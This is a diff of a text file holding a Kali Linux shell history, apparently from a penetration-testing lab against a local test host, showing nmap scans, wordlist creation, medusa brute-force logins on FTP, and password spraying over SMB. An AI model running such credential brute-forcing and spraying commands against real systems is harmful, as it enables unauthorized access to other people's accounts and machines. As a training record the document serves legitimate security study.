@@ -22,10 +22,7 @@ varredura.txt
 
 kali㉿kali)-[~]
 └─$ history
-    1  ifconfid
-    2  ip
     3  ip a
-    4  init 0
     5  nmap -v -T5 -sS -Pn --open 192.168.56.0/24
     6  nmap -o 192.168.56.101
     7  nmap -O 192.168.56.101
@@ -43,8 +40,6 @@ kali㉿kali)-[~]
    19  clear
    20  echo -e "use\nmsfadmin\nadmin\nroot" > users.txt
    21  echo -e "123456\npassword\nqwerty\nmsfadmin" > pass.txt
-   22  medusa -h 192.168.56.101 -U usesrs.txt -P pass.txt -M ftp -t 
-   23  medusa -h 192.168.56.101 -U usesrs.txt -P pass.txt -M ftp -t 6
    24  medusa -h 192.168.56.101 -U users.txt -P pass.txt -M ftp -t 6
    25  ftp 192.168.56.101
    26  echo -e "user\nmsfadmin\nadmin\nroot" > users.txt
@@ -55,11 +50,7 @@ kali㉿kali)-[~]
    31  less enum4_output.txt
    32  echo -e "user\nmsfadmin\nservice" > smb_users.txt
    33  echo -e "123456\npassword\nWelcome123\nmsfadmin" > senhas_spray.txt
-   34  clear
-   35  medusa -h 192.168.56.101 -U smb_users.txt -P senhas_spray.txt -M smbnet -t 2 -T  50
    36  medusa -h 192.168.56.101 -U smb_users.txt -P senhas_spray.txt -M smbnt -t 2 -T  50
-   37  clear
    38  smbclient -L //192.168.56.101 -U msfadmin
-   39  clear
    40  history
    41  clear
